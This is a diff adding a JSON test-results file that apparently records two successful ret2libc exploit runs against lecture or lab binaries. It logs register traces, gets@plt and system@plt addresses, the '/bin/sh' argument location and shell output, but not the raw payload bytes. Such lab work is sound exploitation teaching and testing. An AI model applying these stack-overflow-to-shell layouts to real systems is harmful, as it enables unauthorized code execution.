@@ -1,0 +1,106 @@
+[
+  {
+    "variant": "ret2libc1_extra_ret",
+    "result": "PASS",
+    "payload_len": 128,
+    "description": "lecture ret2libc1 layout plus one extra ret (0x08048558) before system@plt",
+    "payload_sha256": "b730e6435792b184c55a69a9aca6360ef02a8e4f535d98e6614e2efcc469293d",
+    "run_status": "guest_exit(0)",
+    "error": null,
+    "events": [
+      {
+        "event": "extra ret entered",
+        "address": "0x08048558",
+        "registers": {
+          "eip": 134514008,
+          "esp": 2146684432,
+          "ebp": 1094795585,
+          "eax": 0,
+          "ebx": 0,
+          "ecx": 2417862080,
+          "edx": 2417866908
+        },
+        "next_eip": "0x8048460"
+      },
+      {
+        "event": "system@plt entered via ret",
+        "address": "0x08048460",
+        "registers": {
+          "eip": 134513760,
+          "esp": 2146684436,
+          "ebp": 1094795585,
+          "eax": 0,
+          "ebx": 0,
+          "ecx": 2417862080,
+          "edx": 2417866908
+        },
+        "esp_mod_16": 4,
+        "dword_esp_return_slot": "0xcccccccc",
+        "dword_esp_plus_4_argument": "0x8048720",
+        "argument_string": "/bin/sh"
+      }
+    ],
+    "raw_output_latin1": "RET2LIBC >_<\n/bin/sh: 0: can't access tty; job control turned off\n$ ROP_VARIANT_OK_ret2libc1_extra_ret\n$ /\n$ 42\n$ "
+  },
+  {
+    "variant": "ret2libc2_direct",
+    "result": "PASS",
+    "payload_len": 128,
+    "payload_sha256": "43d39faf8a53536ce38e67bddc102e982fdfc1e7fb8a4339afd3afa9ef2aa469",
+    "run_status": "guest_exit(0)",
+    "error": null,
+    "events": [
+      {
+        "event": "gets@plt entered",
+        "call_number": 1,
+        "registers": {
+          "eip": 134513760,
+          "esp": 2146684284,
+          "ebp": 2146684424,
+          "eax": 2146684316,
+          "ebx": 0,
+          "ecx": 19,
+          "edx": 2417866896
+        },
+        "return_address": "0x80486bf",
+        "argument_pointer": "0x7ff3cd9c",
+        "called_from_main": true
+      },
+      {
+        "event": "gets@plt entered",
+        "call_number": 2,
+        "registers": {
+          "eip": 134513760,
+          "esp": 2146684432,
+          "ebp": 1094795585,
+          "eax": 0,
+          "ebx": 0,
+          "ecx": 2417862080,
+          "edx": 2417866908
+        },
+        "return_address": "0x8048490",
+        "argument_pointer": "0x804a080",
+        "called_from_main": false
+      },
+      {
+        "event": "system@plt entered via ret",
+        "address": "0x08048490",
+        "registers": {
+          "eip": 134513808,
+          "esp": 2146684436,
+          "ebp": 1094795585,
+          "eax": 134520960,
+          "ebx": 0,
+          "ecx": 2417862080,
+          "edx": 2417866908
+        },
+        "esp_mod_16": 4,
+        "dword_esp_return_slot": "0x804a080",
+        "dword_esp_plus_4_argument": "0x804a080",
+        "argument_string": "/bin/sh",
+        "buf2_bytes": "2f62696e2f736800"
+      }
+    ],
+    "raw_output_latin1": "Something surprise here, but I don't think it will work.\nWhat do you think ?/bin/sh: 0: can't access tty; job control turned off\n$ ROP_VARIANT_OK_ret2libc2_direct\n$ /\n$ 42\n$ "
+  }
+]
